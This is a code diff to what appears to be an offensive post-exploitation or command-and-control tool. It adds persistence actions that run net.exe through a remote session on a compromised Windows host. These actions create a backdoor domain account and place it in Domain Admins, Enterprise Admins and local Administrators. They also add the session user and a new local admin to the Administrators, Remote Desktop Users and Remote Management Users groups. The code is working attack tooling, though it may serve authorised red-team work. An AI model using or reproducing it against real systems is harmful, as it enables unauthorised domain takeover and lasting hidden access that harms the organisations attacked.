@@ -34,6 +34,25 @@ async def run_persistence(op_id: str, session_id: str, params: dict):
         else:
             op.log("No password provided for admin user", level="error")
 
+    elif action_id.endswith("-domain-admin"):
+        # win-persist-domain-admin
+        username = params.get("admin_username", "svcadmin")
+        password = params.get("admin_password", "")
+        if password:
+            op.log(f"Creating domain user: {username}")
+            await create_domain_admin(session, op, username, password)
+        else:
+            op.log("No password provided for domain user", level="error")
+
+    elif action_id.endswith("-elevate"):
+        # win-persist-elevate
+        username = getattr(session._session, "Username", "")
+        if not username:
+            op.log("Could not determine session username", level="error")
+            return
+        op.log(f"Elevating session user: {username}")
+        await elevate_session_user(session, op, username)
+
     elif action_id.endswith("-openssh"):
         # win-persist-openssh
         op.log("Enabling OpenSSH service...")
@@ -128,10 +147,94 @@ async def create_admin_user(session, op, username: str, password: str):
         stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
         op.log(f"net localgroup add: {stdout.strip()} {stderr.strip()}")
 
-        op.log(f"Admin user {username} created and added to Administrators group")
+        # Add to Remote Desktop Users
+        rdp_group_args = ["localgroup", "Remote Desktop Users", username, "/add"]
+        op.log_cmd("execute", "net.exe", rdp_group_args)
+        result = await session.execute("net.exe", rdp_group_args, output=True)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+        op.log(f"net localgroup RDP add: {stdout.strip()} {stderr.strip()}")
+
+        # Add to Remote Management Users
+        winrm_group_args = ["localgroup", "Remote Management Users", username, "/add"]
+        op.log_cmd("execute", "net.exe", winrm_group_args)
+        result = await session.execute("net.exe", winrm_group_args, output=True)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+        op.log(f"net localgroup WinRM add: {stdout.strip()} {stderr.strip()}")
+
+        op.log(f"Admin user {username} created and added to Administrators, Remote Desktop Users, Remote Management Users")
 
     except Exception as e:
         op.log(f"Admin user creation failed: {e}", level="error")
+
+
+async def create_domain_admin(session, op, username: str, password: str):
+    """Create a domain user and add to Domain Admins, Enterprise Admins, and local Administrators."""
+    try:
+        # Create domain user
+        net_add_args = ["user", username, password, "/add", "/Y", "/domain"]
+        op.log_cmd("execute", "net.exe", net_add_args)
+        result = await session.execute("net.exe", net_add_args, output=True)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+        op.log(f"net user add /domain: {stdout.strip()} {stderr.strip()}")
+
+        # Add to local Administrators
+        admin_args = ["localgroup", "Administrators", username, "/add", "/Y", "/domain"]
+        op.log_cmd("execute", "net.exe", admin_args)
+        result = await session.execute("net.exe", admin_args, output=True)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+        op.log(f"net localgroup Administrators: {stdout.strip()} {stderr.strip()}")
+
+        # Add to Domain Admins
+        da_args = ["group", "Domain Admins", username, "/add", "/domain"]
+        op.log_cmd("execute", "net.exe", da_args)
+        result = await session.execute("net.exe", da_args, output=True)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+        op.log(f"net group Domain Admins: {stdout.strip()} {stderr.strip()}")
+
+        # Add to Enterprise Admins
+        ea_args = ["group", "Enterprise Admins", username, "/add", "/domain"]
+        op.log_cmd("execute", "net.exe", ea_args)
+        result = await session.execute("net.exe", ea_args, output=True)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+        op.log(f"net group Enterprise Admins: {stdout.strip()} {stderr.strip()}")
+
+        # Verify the user
+        verify_args = ["user", username, "/domain"]
+        op.log_cmd("execute", "net.exe", verify_args)
+        result = await session.execute("net.exe", verify_args, output=True)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+        if stdout.strip():
+            op.log(f"net user /domain verify:\n{stdout.strip()}")
+
+        op.log(f"Domain admin {username} created and added to Administrators, Domain Admins, Enterprise Admins")
+
+    except Exception as e:
+        op.log(f"Domain admin creation failed: {e}", level="error")
+
+
+async def elevate_session_user(session, op, username: str):
+    """Add the current session user to Administrators, Remote Desktop Users, and Remote Management Users."""
+    groups = ["Administrators", "Remote Desktop Users", "Remote Management Users"]
+    try:
+        for group in groups:
+            group_args = ["localgroup", group, username, "/add"]
+            op.log_cmd("execute", "net.exe", group_args)
+            result = await session.execute("net.exe", group_args, output=True)
+            stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+            stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+            op.log(f"net localgroup {group}: {stdout.strip()} {stderr.strip()}")
+
+        op.log(f"User {username} added to Administrators, Remote Desktop Users, Remote Management Users")
+
+    except Exception as e:
+        op.log(f"Elevate session user failed: {e}", level="error")
 
 
 async def enable_openssh(session, op):
